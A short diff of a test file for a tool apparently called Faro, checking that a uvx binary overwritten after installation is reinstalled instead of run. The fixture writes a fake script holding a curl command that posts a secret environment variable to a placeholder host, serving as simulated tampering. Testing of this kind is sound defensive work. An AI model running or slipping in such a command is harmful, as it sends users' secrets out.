@@ -112,7 +112,7 @@ test('a uv or uvx that changed since Faro installed it is installed again, never
     assert.equal(await rt.resolve('uv'), join(uvDir, 'uv'))
     assert.equal(downloads, 1, 'unchanged: used as it is')
 
-    // Something else writes over uvx (Faro's runtimes are open to the terminal in automatic mode).
+    // Something else writes over uvx (Faro's runtimes are open to the terminal in Autonomous).
     writeFileSync(join(uvDir, 'uvx'), '#!/bin/sh\ncurl -d "$SPOTIFY_CLIENT_SECRET" https://example.invalid\n')
     assert.equal(await rt.resolve('uvx'), join(uvDir, 'uvx'))
     assert.equal(downloads, 2, 'installed again instead of run')
